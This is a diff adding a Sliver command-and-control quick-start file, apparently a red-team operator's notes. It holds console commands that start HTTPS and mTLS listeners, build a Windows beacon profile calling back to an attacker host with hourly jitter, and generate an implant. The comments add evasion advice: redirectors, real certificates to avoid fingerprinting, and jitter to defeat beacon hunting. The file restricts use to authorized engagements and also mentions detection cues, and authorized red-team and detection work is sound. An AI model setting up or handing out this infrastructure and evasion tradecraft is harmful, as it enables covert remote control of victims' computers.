@@ -1,0 +1,20 @@
+# Sliver C2 — listener + beacon-profile quick-start.
+#
+# `c2up sliver` starts the team server (sliver-server daemon); connect the operator
+# console with `sliver`, then paste the lines below (fill <LHOST>/<DOMAIN> first).
+# Authorized engagements with written ROE only — see ~/c2 for the OPSEC altitude.
+
+# 1) HTTPS listener on 443. Front it with a redirector; load a real cert for prod
+#    (Sliver self-signs by default, which is a JA3/cert tell — see «mtls-c2-sliver»).
+https --lhost 0.0.0.0 --lport 443
+
+# 2) mTLS listener on 8888 — fully-interactive, per-implant client certs.
+mtls --lhost 0.0.0.0 --lport 8888
+
+# 3) A low-and-slow HTTPS BEACON profile: hourly callback, 30-min jitter. The long
+#    sleep + jitter is what breaks fixed-interval beacon hunting — but the inter-arrival
+#    distribution still survives it (blue: «https-beacon-jitter»).
+profiles new beacon --http <LHOST> --seconds 3600 --jitter 1800 --os windows --arch amd64 engage-https
+
+# Generate an implant from the profile when you need one (stage off-host, never in a repo):
+#   profiles generate --save ./implant.exe engage-https
